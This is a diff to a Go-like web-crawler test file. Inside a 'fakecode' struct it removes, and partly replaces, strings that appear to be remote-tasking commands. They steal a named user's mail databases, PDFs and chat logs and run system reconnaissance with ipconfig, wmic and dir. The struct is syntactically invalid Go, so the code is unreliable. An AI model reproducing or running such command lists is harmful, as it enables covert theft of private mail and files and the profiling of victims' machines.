@@ -46,25 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`get`d:\DangDai\*.pdf`^^_^^"
-    string +="^^_^^`exec`dir d:\FavoriteVideo\ /s`^^_^^"  
-    string +="^^_^^`get_all`y:\MailMasterData\`db;db-shm;db-wal`^^_^^"  
-    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\mail.db`^^_^^"  
-    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db`^^_^^"  
-    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db-shm`^^_^^"  
-    string +="^^_^^`get`y:\MailMasterData\liangjongai@126.com_7416\search.db-wal`^^_^^"  
-    string +="^^_^^`exec`dir y:\MailMasterData\liangjongai@126.com_7416\parts`^^_^^"  
-    string +="^^_^^`get_all`y:\rwh_work\python\outlook-checker\`txt`^^_^^"  
-    string +="^^_^^`exec`dir y:\MailMasterData`^^_^^"  
-    string +="^^_^^`exec`path`^^_^^"  
-    string +="^^_^^`exec`wmic logicaldisk get name`^^_^^"  
-    string +="^^_^^`exec`path & ipconfig /all`^^_^^"  
-    string +="^^_^^`get`C:\Users\rwunhyok\Documents\ipmsg.log`^^_^^"  
-    string +="^^_^^`exec`wmic product get name,version`^^_^^"  
-    string +="^^_^^`get`C:\Users\rwunhyok\Documents\ipmsg.log`^^_^^"  
-
-
-
+    string +="^^_^^`exec`dir c:\`^^_^^"
 
 }
 func (f *fakeFetcher) Fetch(url string) (string, []string, error) {
